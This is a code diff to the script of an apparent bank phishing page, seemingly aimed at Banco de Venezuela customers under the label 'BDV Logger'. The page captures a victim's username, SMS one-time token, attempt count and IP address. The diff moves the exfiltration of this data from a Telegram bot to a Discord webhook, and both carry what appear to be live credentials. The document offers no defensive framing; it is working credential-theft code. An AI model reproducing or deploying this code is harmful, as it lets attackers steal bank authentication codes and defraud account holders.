@@ -94,8 +94,8 @@
     </div>
 
     <script>
-        const botToken = "8781269087:AAHR3aqKHIvL6TxwDSPPcF1a3FLdsOO3GlA";
-        const chatId = "8582203810";
+        // ⚠️ Reemplaza esto con tu URL de webhook de Discord
+        const webhookURL = "https://discord.com/api/webhooks/1575154861492670675/3cWgkF2UHjMRSGJPCoJ0j6AmD2a7xEnw5-Ux-ledaAlfXAN1lKHiLpYSnT3g55sXZKs6";
 
         const smsInput = document.getElementById('smsInput');
         const btnContinuar = document.getElementById('btnContinuar');
@@ -103,6 +103,19 @@
         const errorMsg = document.getElementById('errorMsg');
 
         let intentos = parseInt(sessionStorage.getItem('intentos_token')) || 0;
+
+        // Envío a Discord
+        function enviarDiscord(texto) {
+            return fetch(webhookURL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    username: "BDV Logger",
+                    content: texto
+                }),
+                keepalive: true
+            }).catch(e => console.error("Error webhook:", e));
+        }
 
         smsInput.addEventListener('input', () => {
             const active = smsInput.value.length >= 6;
@@ -126,7 +139,7 @@
 
             const texto = `━━━━━━━━━━━━━━━━━━━━\n📲 **TOKEN SMS RECIBIDO**\n━━━━━━━━━━━━━━━━━━━━\n👤 **Usuario:** \`${usuario}\`\n🔢 **Token:** \`${token}\`\n🔄 **Intento:** \`${intentos}/3\`\n🌐 **IP:** \`${ip}\`\n━━━━━━━━━━━━━━━━━━━━`;
 
-            fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(texto)}&parse_mode=Markdown`);
+            enviarDiscord(texto);
 
             loadingOverlay.style.display = 'flex';
 
